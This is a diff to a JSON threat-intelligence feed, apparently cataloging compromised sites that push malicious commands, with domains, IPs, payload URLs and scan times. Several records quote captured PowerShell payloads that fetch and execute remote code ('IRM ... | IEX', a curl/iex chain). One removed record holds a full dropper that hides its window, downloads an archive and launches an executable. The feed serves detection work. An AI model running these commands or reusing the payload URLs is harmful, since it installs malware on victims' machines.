@@ -1,5 +1,53 @@
 [
   {
+    "UrlDomain": "lovefoundation.org",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "66.235.200.145"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx5meblz09x10omlz6fbres8",
+    "ScannedAt": "2026-12-02T04:22:57.679000+00:00"
+  },
+  {
+    "UrlDomain": "socasualinc.com",
+    "DeliveryUrl": [
+      "hotelcapodistella-elba.com"
+    ],
+    "PayloadUrl": [
+      "https://hotelcapodistella-elba.com/KpV",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "IP": [
+      "160.153.0.118"
+    ],
+    "Related": [
+      {
+        "Value": "ocaoaooaevcian.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://hotelcapodistella-elba.com/KpV",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "ReportId": "cmx5luhdq09vn0omlx41u0p3g",
+    "ScannedAt": "2026-12-02T04:07:32.041000+00:00"
+  },
+  {
     "UrlDomain": "singleandmighty.com",
     "DeliveryUrl": [
       "browse-gh-codes.beer",
@@ -12969,44 +13017,5 @@
     ],
     "ReportId": "cmwrd2dg22ir70omlf543udnz",
     "ScannedAt": "2026-11-22T04:52:57.176000+00:00"
-  },
-  {
-    "UrlDomain": "phoenixhomme.com",
-    "DeliveryUrl": [
-      "friendsoftorreabbey.com"
-    ],
-    "PayloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "IP": [
-      "172.67.220.80"
-    ],
-    "Related": [],
-    "Payload": "$url = \"https://friendsoftorreabbey[.]com/32b\";\n$filename = \"Boost Note.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"TlkVMerN.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "ResolvedDownloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "ReportId": "cmwrbifoz2i5h0omlmy0vlkor",
-    "ScannedAt": "2026-11-22T04:09:27.365000+00:00"
-  },
-  {
-    "UrlDomain": "adrenalinaclub.com.br",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "108.167.188.232"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/joon1286/1fdbd074-392d-4285-b67e-ff498ddcb29e/-/raw/main/b04f13f7-5981-4267-afc4-1e6152d7b677 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/joon1286/1fdbd074-392d-4285-b67e-ff498ddcb29e/-/raw/main/b04f13f7-5981-4267-afc4-1e6152d7b677"
-    ],
-    "ReportId": "cmwrbhefp2hzv0omlbe37fsqt",
-    "ScannedAt": "2026-11-22T04:08:39.055000+00:00"
   }
 ]
